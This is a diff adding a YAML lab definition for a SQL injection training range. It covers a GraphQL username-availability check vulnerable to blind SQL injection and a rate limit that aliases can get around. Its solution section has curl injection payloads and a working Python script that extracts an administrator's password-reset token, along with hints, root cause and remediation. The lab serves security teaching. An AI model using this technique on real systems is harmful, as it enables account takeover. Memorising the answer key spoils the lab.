@@ -1,0 +1,115 @@
+# GQL-03 — Username availability with aliases
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-03
+order: 43
+title: Username availability with aliases
+category: graphql-api
+technique: blind
+api: graphql
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A per-request rate limit, and aliases that put twenty questions in one request.
+scenario: The Next sign-up form asks <code>usernameAvailable(username:)</code> as you type. The answer is only true or false,
+  and requests that check usernames are limited to ten a minute. The limit counts HTTP requests; GraphQL aliases can ask
+  the same field many times in one of them. The lookup concatenates the username.
+objective: 'Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account: its token
+  is in <code>password_resets</code> (columns <code>user_id</code>, <code>token</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>, choose a new password and
+  sign in.'
+application:
+  feature: graphql.username_available
+  feature_name: NexaMart Next GraphQL usernameAvailable
+  route: POST /graphql (usernameAvailable)
+  parameter: username (GraphQL argument; aliases allowed)
+  query_context: String literal in WHERE username = '…'; the answer is only available or not
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl and Python 3, with the traffic of the tab the Launch button opened.
+- BLD-02 helps.
+learning_objectives:
+- Use aliases to ask one field many times in a single request.
+- Run a blind binary search on all characters in parallel.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- <code>administrator</code> is taken and <code>nosuchuser</code> is free. Try a condition after <code>administrator'</code>.
+- The eleventh request in a minute gets HTTP 429. How many fields can one request hold?
+- '<code>a: usernameAvailable(…) b: usernameAvailable(…)</code> are two answers in one request.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The sign-up check, for a taken and a free name:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ a: usernameAvailable(username: \"administrator\") b: usernameAvailable(username: \"nosuchuser\") }"}
+      JSON
+  - text: 'A true condition keeps <code>administrator</code> taken (false); a false one makes it free (true):'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ t: usernameAvailable(username: \"administrator' AND 1=1-- -\") f: usernameAvailable(username: \"administrator' AND 1=2-- -\") }"}
+      JSON
+  - text: 'Ten requests a minute are not enough for one question each, but one request can carry an alias for each of the
+      20 token characters. Seven requests finish a binary search on all of them (save as <code>aliases.py</code>, fill in
+      your cookie):'
+    code: |-
+      import json, urllib.request
+      SHOP, C = "http://127.0.0.1:8380", "nexamart_session=<your cookie value>"
+      Q = "(SELECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1)"
+      lo, hi = [47] * 20, [122] * 20
+      while any(a < b for a, b in zip(lo, hi)):
+          mids = [(a + b) // 2 for a, b in zip(lo, hi)]
+          fields = " ".join(f'p{i}: usernameAvailable(username: "administrator\' AND '
+                            f'ASCII(SUBSTRING({Q},{i + 1},1))>{m}-- -")' for i, m in enumerate(mids))
+          req = urllib.request.Request(SHOP + "/graphql", json.dumps({"query": "{ " + fields + " }"}).encode(),
+                                       {"Content-Type": "application/json", "Cookie": C})
+          data = json.load(urllib.request.urlopen(req))["data"]
+          for i, m in enumerate(mids):  # taken (false) means the condition was true
+              lo[i], hi[i] = (m + 1, hi[i]) if not data[f"p{i}"] else (lo[i], m)
+      print("".join(map(chr, lo)))
+  - text: Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose a new password and
+      sign in as <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: username (GraphQL argument) — sent to POST /graphql (usernameAvailable).'
+- 'Feature: NexaMart Next GraphQL usernameAvailable.'
+- The rate limit counts HTTP requests that contain the field, not how many times it is asked.
+- While this lab runs in vulnerable mode the resolver dispatches to username_taken() in vulnerable/api_graphql.py; otherwise
+  the parameterised username_taken() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE username = ''…'') and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: The resolver builds its SQL statement by inserting the username into the query text, which turns the availability
+  answer into a yes/no oracle. A limit per HTTP request does not limit a GraphQL API, where aliases repeat a field as often
+  as the client likes.
+remediation: 'Bind the username as a driver parameter, as username_taken() in repositories/api.py does. Count limits per
+  resolved field (or by query cost), not per HTTP request. Defence in depth: a least-privilege database account per application,
+  statement timeouts and generic error messages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-03
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.username_taken
+  secure: nexamart.storefront.repositories.api.username_taken
+regression_test: tests/test_labs.py::x_gql03
